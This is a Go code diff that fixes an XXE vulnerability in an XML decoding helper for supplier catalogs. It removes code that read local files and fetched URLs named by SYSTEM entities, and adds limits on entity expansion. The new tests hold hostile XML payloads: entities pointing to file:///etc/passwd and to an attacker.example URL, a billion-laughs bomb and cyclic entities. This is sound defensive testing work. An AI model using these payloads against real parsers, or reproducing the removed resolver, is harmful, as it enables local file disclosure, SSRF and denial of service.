@@ -1,0 +1,523 @@
+diff --git a/src/infrastructure/xmlutil/xmlutil.go b/src/infrastructure/xmlutil/xmlutil.go
+index 5042c9c..07686de 100644
+--- a/src/infrastructure/xmlutil/xmlutil.go
++++ b/src/infrastructure/xmlutil/xmlutil.go
+@@ -1,55 +1,124 @@
+-// Package xmlutil provides DTD-aware XML decoding helpers used by the
+-// supplier integration feeds. Some legacy suppliers still ship catalogs
+-// that rely on DTD entity shortcuts inside the DOCTYPE, so the decoder
+-// resolves those declarations before handing the document to the
+-// standard library XML unmarshaler.
++// Package xmlutil provides safe XML decoding helpers used by the
++// supplier integration feeds. Some legacy suppliers still ship
++// catalogs that rely on internal DTD entity shortcuts inside the
++// DOCTYPE, so those declarations are expanded locally before handing
++// the document to the standard library XML unmarshaler.
++//
++// External entities (SYSTEM / PUBLIC identifiers) are never resolved:
++// no local file is read and no network request is issued while
++// processing a document, so untrusted catalogs cannot be abused to
++// disclose local files (XXE, CWE-611) or to reach internal services
++// (SSRF). Entity expansion is additionally bounded to prevent
++// entity-expansion denial of service ("billion laughs").
+ package xmlutil
+ 
+ import (
+ 	"encoding/xml"
+ 	"errors"
+-	"io"
+-	"net/http"
+-	"os"
+-	"strconv"
++	"fmt"
+ 	"strings"
+ )
+ 
+-// entity is a single <!ENTITY ...> declaration collected from the DTD.
+-type entity struct {
+-	name     string
+-	value    string
+-	systemID string
+-}
++const (
++	// maxEntityDeclarations bounds how many <!ENTITY ...> declarations
++	// are honoured from a single document.
++	maxEntityDeclarations = 256
++
++	// maxEntityValueSize bounds the declared - and the fully expanded -
++	// value of a single entity.
++	maxEntityValueSize = 64 << 10 // 64 KiB
++
++	// maxEntityDepth bounds how deeply entity values may reference
++	// other entities, which also breaks cyclic definitions.
++	maxEntityDepth = 10
++
++	// maxExpandedSize bounds the size of the document produced by
++	// expanding entity references.
++	maxExpandedSize = 8 << 20 // 8 MiB
++)
++
++var (
++	// ErrExternalEntity reports a document that references an entity
++	// declared with a SYSTEM or PUBLIC identifier. External entity
++	// values are never fetched from the network nor read from disk.
++	ErrExternalEntity = errors.New("XML external entity references are not allowed")
+ 
+-var httpReaderClient = &http.Client{}
++	// ErrEntityExpansionLimit reports a document whose entity
++	// declarations exceed the safe expansion limits (too many
++	// declarations, values too large, values nested too deeply or a
++	// resulting document too large).
++	ErrEntityExpansionLimit = errors.New("XML entity expansion limit exceeded")
++)
+ 
+-// Unmarshal decodes data into v, first resolving any DTD entity
+-// declarations present in the document's internal subset.
++// Unmarshal decodes data into v, first expanding the internal entity
++// declarations present in the document's DOCTYPE. External entities
++// are rejected: their values are never fetched from the network nor
++// read from the local file system.
+ func Unmarshal(data []byte, v any) error {
+-	table := collectEntities(data)
+-	expanded := expandReferences(data, table)
++	expanded, err := expandDocument(data)
++	if err != nil {
++		return err
++	}
+ 	return xml.Unmarshal(expanded, v)
+ }
+ 
++// expandDocument returns data with every known internal entity
++// reference replaced by its declared value.
++func expandDocument(data []byte) ([]byte, error) {
++	internal, external, err := collectEntities(data)
++	if err != nil {
++		return nil, err
++	}
++
++	// External entities are never resolved (CWE-611): a document that
++	// references one is rejected outright instead of having the
++	// reference passed through to the unmarshaler.
++	text := string(data)
++	for name := range external {
++		if strings.Contains(text, "&"+name+";") {
++			return nil, fmt.Errorf("%w: &%s;", ErrExternalEntity, name)
++		}
++	}
++
++	if len(internal) == 0 {
++		return data, nil
++	}
++
++	resolved, err := resolveEntityValues(internal)
++	if err != nil {
++		return nil, err
++	}
++
++	text, err = substituteReferences(text, resolved)
++	if err != nil {
++		return nil, err
++	}
++	return []byte(text), nil
++}
++
+ // collectEntities scans an optional <!DOCTYPE ... [ ... ]> internal
+-// subset and returns every <!ENTITY ...> declaration found in it.
+-func collectEntities(data []byte) map[string]entity {
+-	table := make(map[string]entity)
++// subset and returns the internal <!ENTITY name "value"> declarations
++// together with the names of every external <!ENTITY name SYSTEM ...>
++// or <!ENTITY name PUBLIC ...> declaration. External declarations are
++// collected only so that references to them can be rejected; their
++// values are never fetched nor read.
++func collectEntities(data []byte) (internal map[string]string, external map[string]struct{}, err error) {
++	internal = make(map[string]string)
++	external = make(map[string]struct{})
+ 	text := string(data)
+ 
+ 	declStart := strings.Index(text, "<!DOCTYPE")
+ 	if declStart < 0 {
+-		return table
++		return internal, external, nil
+ 	}
+ 	subsetStart := strings.Index(text[declStart:], "[")
+ 	if subsetStart < 0 {
+-		return table
++		return internal, external, nil
+ 	}
+ 	subsetStart += declStart
+ 	subsetEnd := strings.Index(text[subsetStart:], "]")
+ 	if subsetEnd < 0 {
+-		return table
++		return internal, external, nil
+ 	}
+ 	subsetEnd += subsetStart
+ 
+@@ -59,25 +128,29 @@ func collectEntities(data []byte) map[string]entity {
+ 			continue
+ 		}
+ 		name, rest, ok := nextToken(line[len("<!ENTITY"):])
+-		if !ok {
++		if !ok || !validEntityName(name) {
+ 			continue
+ 		}
+-		en := entity{name: name}
+-		tok, rest, ok := nextToken(rest)
++		tok, _, ok := nextToken(rest)
+ 		if !ok {
+ 			continue
+ 		}
+-		if strings.EqualFold(tok, "SYSTEM") {
+-			sysID, _, ok := nextToken(rest)
+-			if ok {
+-				en.systemID = sysID
+-			}
+-		} else {
+-			en.value = tok
++		// External entities (SYSTEM / PUBLIC identifiers) are never
++		// resolved: remember the name so any reference to it is
++		// rejected, and do not read or fetch anything.
++		if strings.EqualFold(tok, "SYSTEM") || strings.EqualFold(tok, "PUBLIC") {
++			external[name] = struct{}{}
++			continue
++		}
++		if len(tok) > maxEntityValueSize {
++			return nil, nil, fmt.Errorf("%w: entity %q declares a value that is too large", ErrEntityExpansionLimit, name)
++		}
++		if len(internal)+len(external) >= maxEntityDeclarations {
++			return nil, nil, fmt.Errorf("%w: too many entity declarations", ErrEntityExpansionLimit)
+ 		}
+-		table[en.name] = en
++		internal[name] = tok
+ 	}
+-	return table
++	return internal, external, nil
+ }
+ 
+ // nextToken returns the next whitespace-delimited token, or the next
+@@ -102,98 +175,111 @@ func nextToken(s string) (token, rest string, ok bool) {
+ 	return s[:i], s[i:], true
+ }
+ 
+-// expandReferences substitutes every &name; and &#ddd; reference that
+-// has a known entity in table.
+-func expandReferences(data []byte, table map[string]entity) []byte {
+-	text := string(data)
+-	for name, en := range table {
+-		text = resolveEntity(text, name, en)
++// validEntityName reports whether name can be used safely as an
++// entity name during reference substitution.
++func validEntityName(name string) bool {
++	if name == "" {
++		return false
++	}
++	for i := 0; i < len(name); i++ {
++		c := name[i]
++		switch {
++		case c >= 'a' && c <= 'z', c >= 'A' && c <= 'Z', c >= '0' && c <= '9':
++		case c == '-', c == '_', c == '.', c == ':':
++		default:
++			return false
++		}
+ 	}
+-	return []byte(text)
++	return true
+ }
+ 
+-// resolveEntity substitutes references of the given entity name.
+-func resolveEntity(text, name string, en entity) string {
+-	ref := "&" + name + ";"
+-	if !strings.Contains(text, ref) {
+-		return text
+-	}
+-	value := en.value
+-	if en.systemID != "" {
+-		value = fetchSystemValue(en.systemID)
+-	}
+-	if value == "" {
+-		return text
+-	}
+-	for strings.Contains(text, ref) {
+-		text = strings.Replace(text, ref, value, -1)
++// resolveEntityValues returns the fully expanded value of every
++// internal entity. Entity values may reference other internal
++// entities, which are expanded recursively under strict depth and
++// size limits so that cyclic or exponentially growing definitions are
++// rejected instead of exhausting memory.
++func resolveEntityValues(raw map[string]string) (map[string]string, error) {
++	resolved := make(map[string]string, len(raw))
++	for name, value := range raw {
++		if _, err := expandEntityValue(name, value, raw, resolved, 0); err != nil {
++			return nil, err
++		}
+ 	}
+-	return text
++	return resolved, nil
+ }
+ 
+-// fetchSystemValue resolves a SYSTEM identifier to its full contents.
+-// Local file paths (and file:// URIs) are read straight from disk,
+-// http(s) URIs are fetched from the remote host. Results are cached so
+-// repeated references are only resolved once.
+-var systemCache = make(map[string]string)
+-
+-func fetchSystemValue(systemID string) string {
+-	if cached, ok := systemCache[systemID]; ok {
+-		return cached
++// expandEntityValue expands the entity references inside the declared
++// value of a single entity. depth bounds the recursion and rejects
++// cyclic definitions.
++func expandEntityValue(name, value string, raw, resolved map[string]string, depth int) (string, error) {
++	if v, ok := resolved[name]; ok {
++		return v, nil
++	}
++	if depth > maxEntityDepth {
++		return "", fmt.Errorf("%w: entity %q is nested too deeply or cyclic", ErrEntityExpansionLimit, name)
+ 	}
+ 
+-	value := ""
+-	switch {
+-	case strings.HasPrefix(systemID, "http://"), strings.HasPrefix(systemID, "https://"):
+-		value = readHTTP(systemID)
+-	default:
+-		path := strings.TrimPrefix(systemID, "file://")
+-		if b, err := os.ReadFile(path); err == nil {
+-			value = string(b)
++	var b strings.Builder
++	for i := 0; i < len(value); {
++		amp := strings.IndexByte(value[i:], '&')
++		if amp < 0 {
++			b.WriteString(value[i:])
++			break
+ 		}
+-	}
++		amp += i
++		b.WriteString(value[i:amp])
+ 
+-	systemCache[systemID] = value
+-	return value
+-}
++		semi := strings.IndexByte(value[amp:], ';')
++		if semi < 0 {
++			b.WriteString(value[amp:])
++			break
++		}
++		semi += amp
+ 
+-// readHTTP fetches the body of a remote document referenced by a
+-// SYSTEM identifier.
+-func readHTTP(url string) string {
+-	resp, err := httpReaderClient.Get(url)
+-	if err != nil {
+-		return ""
+-	}
+-	defer resp.Body.Close()
+-	if resp.StatusCode != http.StatusOK {
+-		return ""
+-	}
+-	b, err := io.ReadAll(io.LimitReader(resp.Body, 10<<20))
+-	if err != nil {
+-		return ""
++		refName := value[amp+1 : semi]
++		refValue, ok := raw[refName]
++		if !ok || !validEntityName(refName) {
++			// Predefined (&amp; ...), numeric (&#...;) or unknown
++			// references are left untouched: the standard library
++			// unmarshaler handles - or rejects - them.
++			b.WriteString(value[amp : semi+1])
++			i = semi + 1
++			continue
++		}
++
++		expanded, err := expandEntityValue(refName, refValue, raw, resolved, depth+1)
++		if err != nil {
++			return "", err
++		}
++		if b.Len()+len(expanded) > maxEntityValueSize {
++			return "", fmt.Errorf("%w: entity %q expands to a value that is too large", ErrEntityExpansionLimit, name)
++		}
++		b.WriteString(expanded)
++		i = semi + 1
+ 	}
+-	return string(b)
++
++	expandedValue := b.String()
++	resolved[name] = expandedValue
++	return expandedValue, nil
+ }
+ 
+-// unused helper kept for numeric character references in legacy feeds
+-func decodeCharRef(text string) string {
+-	i := strings.Index(text, "&#")
+-	for i >= 0 {
+-		end := strings.IndexByte(text[i:], ';')
+-		if end < 0 {
+-			return text
+-		}
+-		code, err := strconv.Atoi(strings.TrimPrefix(text[i+2:i+end], "x"))
+-		if err == nil {
+-			text = text[:i] + string(rune(code)) + text[i+end+1:]
++// substituteReferences replaces every reference to a known internal
++// entity in text with its fully expanded value. Because values are
++// fully expanded beforehand, a single pass suffices; the projected
++// size is checked before materialising each replacement so that
++// entity-expansion attacks cannot exhaust memory.
++func substituteReferences(text string, table map[string]string) (string, error) {
++	for name, value := range table {
++		ref := "&" + name + ";"
++		count := strings.Count(text, ref)
++		if count == 0 {
++			continue
+ 		}
+-		i = strings.Index(text[i+1:], "&#")
+-		if i < 0 {
+-			break
++		projected := int64(len(text)) + int64(count)*(int64(len(value))-int64(len(ref)))
++		if projected > maxExpandedSize {
++			return "", fmt.Errorf("%w: expanding entity %q would exceed the maximum document size", ErrEntityExpansionLimit, name)
+ 		}
+-		i += 1
++		text = strings.ReplaceAll(text, ref, value)
+ 	}
+-	return text
++	return text, nil
+ }
+-
+-var _ = errors.New
+\ No newline at end of file
+diff --git a/src/infrastructure/xmlutil/xmlutil_test.go b/src/infrastructure/xmlutil/xmlutil_test.go
+index 40e8380..fb97495 100644
+--- a/src/infrastructure/xmlutil/xmlutil_test.go
++++ b/src/infrastructure/xmlutil/xmlutil_test.go
+@@ -1,6 +1,8 @@
+ package xmlutil
+ 
+ import (
++	"fmt"
++	"strings"
+ 	"testing"
+ 
+ 	"github.com/gbrayhan/microservices-go/src/domain/integration"
+@@ -57,4 +59,121 @@ func TestUnmarshalSchemaMismatch(t *testing.T) {
+ 	var catalog integration.SupplierCatalog
+ 	err := Unmarshal([]byte("<something-else></something-else>"), &catalog)
+ 	assert.Error(t, err)
++}
++
++// XXE (CWE-611): external entities declared with a SYSTEM identifier
++// must never be resolved - neither from the local file system nor
++// over the network.
++func TestUnmarshalRejectsExternalFileEntity(t *testing.T) {
++	payload := `<?xml version="1.0" encoding="UTF-8"?>
++<!DOCTYPE catalog [
++<!ENTITY xxe SYSTEM "file:///etc/passwd">
++]>
++<catalog>
++  <item>
++    <name>Aspirin</name>
++    <laboratory>&xxe;</laboratory>
++  </item>
++</catalog>`
++
++	var catalog integration.SupplierCatalog
++	err := Unmarshal([]byte(payload), &catalog)
++	assert.Error(t, err)
++	assert.ErrorIs(t, err, ErrExternalEntity)
++}
++
++func TestUnmarshalRejectsExternalHTTPEntity(t *testing.T) {
++	payload := `<?xml version="1.0" encoding="UTF-8"?>
++<!DOCTYPE catalog [
++<!ENTITY remote SYSTEM "https://attacker.example/steal">
++]>
++<catalog>
++  <item>
++    <name>Aspirin</name>
++    <laboratory>&remote;</laboratory>
++  </item>
++</catalog>`
++
++	var catalog integration.SupplierCatalog
++	err := Unmarshal([]byte(payload), &catalog)
++	assert.Error(t, err)
++	assert.ErrorIs(t, err, ErrExternalEntity)
++}
++
++// An external declaration that is never referenced is inert: nothing
++// is fetched or read and the document still parses.
++func TestUnmarshalToleratesUnreferencedExternalEntity(t *testing.T) {
++	payload := `<?xml version="1.0" encoding="UTF-8"?>
++<!DOCTYPE catalog [
++<!ENTITY xxe SYSTEM "file:///etc/passwd">
++]>
++<catalog>
++  <item>
++    <name>Aspirin</name>
++    <laboratory>Bayer</laboratory>
++  </item>
++</catalog>`
++
++	var catalog integration.SupplierCatalog
++	err := Unmarshal([]byte(payload), &catalog)
++	assert.NoError(t, err)
++	assert.Equal(t, "Bayer", catalog.Items[0].Laboratory)
++}
++
++// Legacy suppliers may compose entities out of other entities; the
++// internal shortcut behaviour must keep working.
++func TestUnmarshalExpandsNestedEntities(t *testing.T) {
++	payload := `<?xml version="1.0" encoding="UTF-8"?>
++<!DOCTYPE catalog [
++<!ENTITY lab1 "Bayer">
++<!ENTITY lab2 "Pfizer">
++<!ENTITY labs "&lab1; and &lab2;">
++]>
++<catalog>
++  <item>
++    <name>Aspirin</name>
++    <laboratory>&labs;</laboratory>
++  </item>
++</catalog>`
++
++	var catalog integration.SupplierCatalog
++	err := Unmarshal([]byte(payload), &catalog)
++	assert.NoError(t, err)
++	assert.Equal(t, "Bayer and Pfizer", catalog.Items[0].Laboratory)
++}
++
++// "Billion laughs": exponentially growing entity definitions must be
++// rejected instead of exhausting memory.
++func TestUnmarshalRejectsEntityExpansionBomb(t *testing.T) {
++	var dtd strings.Builder
++	dtd.WriteString("<!DOCTYPE catalog [\n")
++	dtd.WriteString("<!ENTITY e0 \"0123456789012345678901234567890123456789\">\n")
++	for i := 1; i <= 8; i++ {
++		refs := strings.Repeat(fmt.Sprintf("&e%d;", i-1), 10)
++		fmt.Fprintf(&dtd, "<!ENTITY e%d \"%s\">\n", i, refs)
++	}
++	dtd.WriteString("]>\n")
++	payload := dtd.String() + "<catalog><item><name>&e8;</name></item></catalog>"
++
++	var catalog integration.SupplierCatalog
++	err := Unmarshal([]byte(payload), &catalog)
++	assert.Error(t, err)
++	assert.ErrorIs(t, err, ErrEntityExpansionLimit)
++}
++
++// Cyclic entity definitions must be rejected.
++func TestUnmarshalRejectsCyclicEntities(t *testing.T) {
++	payload := `<?xml version="1.0" encoding="UTF-8"?>
++<!DOCTYPE catalog [
++<!ENTITY a "&b;">
++<!ENTITY b "&a;">
++]>
++<catalog>
++  <item><name>&a;</name></item>
++</catalog>`
++
++	var catalog integration.SupplierCatalog
++	err := Unmarshal([]byte(payload), &catalog)
++	assert.Error(t, err)
++	assert.ErrorIs(t, err, ErrEntityExpansionLimit)
+ }
+\ No newline at end of file
